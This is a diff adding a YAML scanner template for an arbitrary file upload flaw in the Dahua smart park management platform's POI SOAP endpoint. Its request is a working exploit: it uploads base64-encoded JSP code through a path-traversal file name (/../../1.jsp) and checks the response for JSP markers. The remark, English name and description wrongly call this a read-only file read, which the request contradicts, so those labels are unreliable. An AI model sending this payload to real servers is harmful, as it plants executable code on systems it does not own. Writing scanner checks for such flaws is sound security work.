@@ -1,0 +1,84 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2810
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /emap/webservice/gis/soap/poi
+    Headers: 'Content-Type: application/xml'
+    PostData: |-
+      <soapenv:Envelope xmlns:soapenv="http://schemas.xmlsoap.org/soap/envelope/"
+      xmlns:res="http://response.webservice.poi.mapbiz.emap.dahuatech.com/">
+      <soapenv:Header/>
+      <soapenv:Body>
+      <res:uploadPicFile>
+      <!--type:string-->
+      <arg0>/../../1.jsp</arg0>
+      <!--type:base64Binary-->
+      <arg1>PCVAcGFnZSBpbXBvcnQ9ImphdmEudGV4dC4qLGphdmEudXRpbC4qLGphdmEuaW8uKiIlPgo8JQpTaW1wbGVEYXRlRm9ybWF0IGRmID0gbmV3IFNpbXBsZURhdGVGb3JtYXQoInl5eS1NTS1kZCBISDptbTpzcyIpOwpvdXQucHJpbnRsbihkZi5mb3JtYXQobmV3IERhdGUoKSkpOwpGaWxlIGZpbGUgPSBuZXcgRmlsZShhcHBsaWNhdGlvbi5nZXRSZWFsUGF0aChyZXF1ZXN0LmdldFNlcnZsZXRQYXRoKCkpKTsKZmlsZS5kZWxldGUoKTsKJT4=</arg1>
+      </res:uploadPicFile>
+      </soapenv:Body>
+      </soapenv:Envelope>
+    AdditionalParams: ""
+    Remark: 探测请求：路径穿越/文件读取读取特征文件（只读）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: <%@
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-22
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - dahua
+Tags:
+  - upload
+  - path-traversal
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 大华 智慧园区综合管理平台 poi任意文件上传漏洞
+    Description: |-
+      大华智慧园区综合管理平台是一个集智能化、信息化、网络化、安全化为一体的智慧园区管理平台，旨在为园区提供一站式解决方案，包括安防、能源管理、环境监测、人员管理、停车管理等多个方面。 大华智慧园区综合管理平台在/emap/webservice/gis/soap/poi接口处存在任意文件上传漏洞，可以利用此漏洞获得webshell。
+      路径穿越/文件读取读取特征文件（../../1.jsp），响应命中文件内容特征即判定；只读探测。
+      open_basedir/反代规范化/接口需鉴权时漏报；软 404 由内容特征兜底。
+    Solution: 对文件路径参数做白名单校验并规范化（拒绝 `..`）；限制可读目录；最小权限运行。
+    AffectedProducts: app.name="Dahua 大华 智慧园区管理平台" - 登录页面：
+  en:
+    Name: Dahua Arbitrary File Read
+    Description: |-
+      Path traversal reading a signature file (../../1.jsp); file-content signatures confirm it. Read-only.
+      Misses with open_basedir, proxy normalization, or authenticated endpoints.
+    Solution: Whitelist-validate and normalize file path parameters (reject `..`); restrict readable directories; run with least privilege.
+    AffectedProducts: Dahua
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.yuque.com/lemonlove7/wiki/nq1l3hb9nqfoe0rq
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
